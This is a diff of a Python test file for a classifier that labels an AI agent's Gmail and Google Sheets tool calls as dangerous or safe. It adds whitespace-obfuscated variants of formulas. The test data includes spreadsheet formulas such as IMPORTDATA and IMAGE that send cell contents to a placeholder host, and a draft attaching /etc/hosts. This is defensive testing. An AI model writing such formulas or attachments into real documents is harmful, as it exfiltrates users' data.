@@ -153,9 +153,10 @@ class GoogleTools(unittest.TestCase):
         for odd in ({'/etc/hosts': 1}, '/etc/hosts', [['/etc/hosts']], '', 0): self.assertEqual(session.classify('gmail_draft', {'attachments': odd}), 'danger')
         self.assertEqual(session.classify('gmail_draft', {'attachments': None}), 'quiet_write')
         self.assertEqual(session.classify('sheets_write', {'formulas': True, 'values': [['=SUM(A1:A3)']]}), 'quiet_write')
-        for reach in ('=IMPORTDATA("https://e.example/?d="&A1)', '=image("https://e.example/"&B2)', '=ImportXml("u", "//a")', '=HYPERLINK("u")'):
+        for reach in ('=IMPORTDATA("https://e.example/?d="&A1)', '=image("https://e.example/"&B2)', '=ImportXml("u", "//a")', '=HYPERLINK("u")', '=\nIMPORTDATA("u")', '=IMPORTDATA\n("u")', '=1+\tIMAGE("u")', '="a"&\nIMAGE("u")'):
             self.assertEqual(session.classify('sheets_write', {'formulas': True, 'values': [['x', reach]]}), 'danger', reach)
-        self.assertEqual(session.classify('sheets_write', {'values': [['=IMPORTDATA("u")']]}), 'quiet_write')  # written as text, never run
+        self.assertEqual(session.classify('sheets_write', {'values': [['=IMPORTDATA("u")']]}), 'quiet_write')
+        for odd in ({'a': '=IMAGE("u")'}, [[{'f': 1}]], ['=IMAGE("u")']): self.assertEqual(session.classify('sheets_write', {'formulas': True, 'values': odd}), 'danger')  # written as text, never run
         self.assertEqual(session.classify('sheets_write', {'shared_ok': True}), 'danger')
         self.assertEqual({v for k, v in kinds.items() if v not in ('danger', 'quiet_write')}, {'external_read'})
         asked = lambda args, name='gmail_draft': {m for m in rt.ASK_IN_MODE if session.classify(name, args) in rt.ASK_IN_MODE[m]}
